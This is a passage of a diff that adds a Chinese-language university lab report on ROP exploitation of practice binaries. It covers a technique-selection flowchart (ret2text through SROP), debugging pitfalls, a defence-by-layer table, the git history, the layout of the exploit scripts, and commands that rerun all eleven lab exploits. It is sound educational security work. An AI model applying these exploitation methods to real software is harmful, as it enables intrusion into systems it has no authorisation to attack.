+│ 确认「源缓冲区 → 返回地址」的偏移（cyclic + gdb 动态验证）    │
+└───────────────┬──────────────────────────────────────────┘
+                ▼
+┌─ 3. 按「现成素材」选技术 ───────────────────────────────────┐
+│ 有 system("/bin/sh") 代码？ ──────────────► ret2text        │
+│ 数据段可执行 + 有可控缓冲区？ ────────────► ret2shellcode   │
+│ 有 system@plt + "/bin/sh"？ ─────────────► ret2libc1       │
+│ 有 system@plt 无 "/bin/sh"？ ────────────► ret2libc2       │
+│ 有输出函数（puts/write）+ GOT？ ─────────► 泄露 libc 再 ret2libc │
+│ 无输出、无 system、Partial RELRO？ ──────► ret2dlresolve    │
+│ 64 位且缺 pop rdi/rsi/rdx？ ─────────────► ret2csu         │
+│ 只有 syscall、无 libc（或 libc 未知）？ ──► SROP           │
+└───────────────┬──────────────────────────────────────────┘
+                ▼
+┌─ 4. 构造与验证 ────────────────────────────────────────────┐
+│ 栈布局图 → 逐 dword 写 payload → 本地打通 → 换环境重跑      │
+│ 失败时：core/gdb 看 EIP、RSP、寄存器；strace 看系统调用     │
+└────────────────────────────────────────────────────────────┘</pre>
+
+<h2>4.2 高频踩坑清单（全部来自本实验真实调试）</h2>
+<table>
+<tr><th style="width:26%">现象</th><th style="width:34%">根因</th><th>解法</th></tr>
+<tr><td>偏移 112 能打，第二轮 112 就崩</td><td>main 的 <code>and esp,0xfffffff0</code> 使二次进入对齐变化（112→104）</td><td>动态重算偏移；或用 <code>_start</code> 重新走标准启动路径</td></tr>
+<tr><td>64 位调用 system 时 <code>movaps</code> 崩溃</td><td><code>rsp</code> 未 16 字节对齐</td><td>链中插入一个 <code>ret</code> gadget 调整 8 字节</td></tr>
+<tr><td><code>call [r12]</code> 处 SIGSEGV</td><td>r12 指向 <code>@plt</code> 代码而非函数指针</td><td>改用 <code>@got</code>，或先把指针写进 bss</td></tr>
+<tr><td>ret2dlresolve 在 glibc 2.39 必崩</td><td><code>_dl_fixup</code> 的 versym 越界读</td><td>挑 <code>sym_index</code> 使 versym 读到 0（3.6 节）</td></tr>
+<tr><td>进 plt0 后解析成 setbuffer</td><td>read 的参数占住了栈顶 reloc_index</td><td>pop4 gadget 清栈后再 plt0</td></tr>
+<tr><td>拿到 shell 但命令无回显</td><td>gets 的 stdio 缓冲区把后续命令一起吞了</td><td>分阶段发送并留足间隔（本实验统一 sleep 1s）</td></tr>
+<tr><td>payload 被截断</td><td><code>gets</code> 遇 <code>\n</code> 停止；<code>strcpy</code> 遇 <code>\x00</code> 停止</td><td>检查 payload 字节；必要时换 <code>read</code> 入口</td></tr>
+<tr><td>libc 偏移算错</td><td>题目自带 libc 与运行环境不一致</td><td><code>ldd</code> 取真实路径；或 LibcSearcher/DynELF</td></tr>
+</table>
+
+<h2>4.3 调试方法论：让证据说话</h2>
+<ul>
+<li><b>先静态定位，再动态确认。</b>反编译只给「疑似偏移」，必须用 cyclic + gdb（或试跑）验证。</li>
+<li><b>崩溃先看三样：</b><code>EIP</code>（跳到哪了）、<code>RSP</code>（栈是否错位）、目标地址是否可读写/可执行。</li>
+<li><b>系统调用级取证用 strace：</b>SROP 的 <code>rt_sigreturn=59 → execve</code> 就是最硬的证据。</li>
+<li><b>把「预期」写成断言：</b>脚本里 <code>assert b"\n" not in payload</code>、<code>assert (fake_reloc-jmprel)%8==0</code>，
+让错误在构造阶段就暴露，而不是等到段错误。</li>
+<li><b>可复现性：</b>脚本用 <code>Path(__file__).parent</code> 定位二进制，任何工作目录都能跑；统一由
+<code>verify_all.py</code> 做回归。</li>
+</ul>
+
+<h2>4.4 防御视角：这些攻击是如何被逐层挡住的</h2>
+<table>
+<tr><th style="width:20%">防护</th><th>对本章攻击的影响</th></tr>
+<tr><td>Stack Canary</td><td>覆盖返回地址必然破坏 cookie，<code>__stack_chk_fail</code> 直接终止；需先泄露 canary</td></tr>
+<tr><td>PIE + ASLR</td><td>gadget / GOT / libc 地址全部随机化，必须要有信息泄露；ret2csu 的固定 gadget 地址也失效</td></tr>
+<tr><td>Full RELRO</td><td>GOT 只读，无法改 GOT；ret2dlresolve 依赖的「可写表/可写 GOT」也被削弱</td></tr>
+<tr><td>NX</td><td>shellcode 注入失效，逼攻击者用 ROP</td></tr>
+<tr><td>CFI / CET（IBT + Shadow Stack）</td><td>间接调用目标受限、返回地址有影子栈校验：ret2csu 的 <code>call [r12]</code>、ROP 的 <code>ret</code> 链都会被拦</td></tr>
+<tr><td>编译期加固</td><td><code>-fstack-protector-strong -fPIE -pie -Wl,-z,relro,-z,now -fcf-protection</code>；避免 <code>gets/strcpy</code>，改用 <code>fgets/strncpy/read</code> 并检查长度</td></tr>
+</table>
+<p><b>一句话总结：</b>ROP 的每一步都在「借程序的合法代码做非法的事」。防御的核心不是消灭某一种 gadget，
+而是同时切断<b>控制流劫持</b>（canary/CET）、<b>地址可知</b>（ASLR/PIE）与<b>素材可用</b>（Full RELRO/NX）三条链。</p>
+
+<!-- ========================= 第 5 章 ========================= -->
+<h1 id="ch5">第 5 章　开发过程与提交说明</h1>
+
+<h2>5.1 Git 仓库与提交轨迹</h2>
+<p>完整源码与分阶段提交记录托管于：<b>https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A</b></p>
+<pre>21c2a55 docs: add stack layout diagrams, report sources and demo recording script
+1b1c450 test: add unified automated verification script for all challenges
+bf2d40d feat(advanced): solve SROP (smallest) with forged sigreturn frame
+80a7c56 feat(advanced): solve ret2dlresolve with manual and pwntools exploits
+4d98e30 feat(medium): solve ret2csu (level5) x64 ROP challenge
+4cee9ef feat(basic): solve ret2libc3 with two-stage GOT leak and libc calculation
+200fc52 feat(basic): solve ret2libc2 with two payload strategies
+39581f1 feat(basic): solve ret2libc1 with forged cdecl stack frame
+5cfefce feat(basic): solve ret2syscall via int 0x80 gadgets
+8131b6b feat(basic): solve ret2shellcode with RWX bss buffer and patch tool
+7cf8590 feat(basic): solve ret2text and add exploit script
+63a65cc chore: initialize ex2A workspace and environment setup
+
+--- 21c2a55 docs: add stack layout diagrams, report sources and demo recording script
+
+ report/assets/checksec.txt          |  79 +++++++++
+ report/assets/env.txt               |  27 ++++
+ report/assets/gdb_ret2csu.txt       |  21 +++
+ report/assets/gdb_ret2dlresolve.txt |  15 ++
+ report/assets/gdb_ret2text.txt      |  10 ++
+ report/assets/gdb_srop.txt          |  13 ++
+ report/assets/libc.txt              |  14 ++
+ report/assets/strace_srop.txt       |  20 +++
+ report/build_report.py              |  45 ++++++
+ report/part0_head.html              | 133 +++++++++++++++
+ report/part1_ch1.html               | 109 +++++++++++++
+ report/part2_ch2.html               | 269 +++++++++++++++++++++++++++++++
+ report/part3_ch3.html               | 312 ++++++++++++++++++++++++++++++++++++
+ report/part4_ch45.html              | 126 +++++++++++++++
+ video/demo.sh                       |  91 +++++++++++
+ video/rec.py                        |  49 ++++++
+ 16 files changed, 1333 insertions(+)
+--- 1b1c450 test: add unified automated verification script for all challenges
+
+ src/verify_all.py | 92 +++++++++++++++++++++++++++++++++++++++++++++++++++++++
+ 1 file changed, 92 insertions(+)
+--- bf2d40d feat(advanced): solve SROP (smallest) with forged sigreturn frame
+
+ src/03_advanced_rop/srop_smallest/exp_srop.py | 145 ++++++++++++++++++++++++++
+ src/03_advanced_rop/srop_smallest/smallest    | Bin 0 -> 408 bytes
+ 2 files changed, 145 insertions(+)</pre>
+<div class="cap">图 5-1　<code>git log --oneline --stat</code> 节选（完整记录见仓库）</div>
+
+<h2>5.2 源码目录说明</h2>
+<pre>郭海翔_202628015059009_ex2A_src/
+├── 01_basic_rop/
+│   ├── ret2text/            ret2text, ret2text.c, exp_ret2text.py
+│   ├── ret2shellcode/       ret2shellcode, exp_ret2shellcode.py, patch_rwx.py, ret2shellcode_rwx
+│   ├── ret2syscall/         ret2syscall, exp_ret2syscall.py
+│   ├── ret2libc1/           ret2libc1, exp_ret2libc1.py
+│   ├── ret2libc2/           ret2libc2, exp_ret2libc2_v1_pop.py, exp_ret2libc2_v2_reuse.py
+│   └── ret2libc3/           ret2libc3, libc.so.6.orig, exp_ret2libc3.py
+├── 02_medium_rop/ret2csu_level5/       level5, libc.so.6, exp_ret2csu.py
+├── 03_advanced_rop/
+│   ├── ret2dlresolve_pwn200/           main_partial_relro_32, main.c, exp_manual.py, exp_auto.py
+│   └── srop_smallest/                  smallest, exp_srop.py
+└── verify_all.py                       一键回归（11/11）</pre>
+
+<h2>5.3 一键复现</h2>
+<pre># 依赖：python3 + pwntools + 32 位运行库（Ubuntu: sudo apt install libc6-i386）
+$ cd 郭海翔_202628015059009_ex2A_src
+$ python3 verify_all.py            # 全部 11 个利用，约 30 秒
+$ python3 verify_all.py -k basic   # 只跑基础题
+
+# 单题复现（任意目录均可）
+$ python3 01_basic_rop/ret2text/exp_ret2text.py
+$ python3 03_advanced_rop/ret2dlresolve_pwn200/exp_manual.py
+$ INTERACTIVE=1 python3 03_advanced_rop/srop_smallest/exp_srop.py   # 交互式 shell</pre>
+
+<!-- ========================= 附录 ========================= -->
+<h1 id="appa">附录 A　一键回归验证与关键证据</h1>
+<pre>$ python3 verify_all.py
+==============================================================================
+级别        题目                              耗时      结果
+==============================================================================
+basic     ret2text                          1.3s  PASS (OK)
+basic     ret2shellcode                     4.2s  PASS (OK)
+basic     ret2syscall                       1.2s  PASS (OK)
+basic     ret2libc1                         1.2s  PASS (OK)
+basic     ret2libc2 (pop ebx 平衡栈)            1.2s  PASS (OK)
+basic     ret2libc2 (栈槽复用)                  1.2s  PASS (OK)
+basic     ret2libc3 (GOT 泄露)                1.3s  PASS (OK)
+medium    ret2csu (level5)                  1.5s  PASS (OK)
+advanced  ret2dlresolve (手工)                 1.5s  PASS (OK)
+advanced  ret2dlresolve (pwntools)           1.5s  PASS (OK)
+advanced  SROP (smallest)                   2.4s  PASS (OK)
+------------------------------------------------------------------------------
+合计: 11/11 通过</pre>
+
+<p class="small">附：本报告所有截图均为真实命令输出，原始文件位于仓库 <code>report/assets/</code>
+（<code>env.txt</code>、<code>checksec.txt</code>、<code>libc.txt</code>、<code>gdb_ret2text.txt</code>、<code>gdb_ret2csu.txt</code>、
+<code>gdb_ret2dlresolve.txt</code>、<code>strace_srop.txt</code>），可逐条复核。</p>
+</body>
+</html>
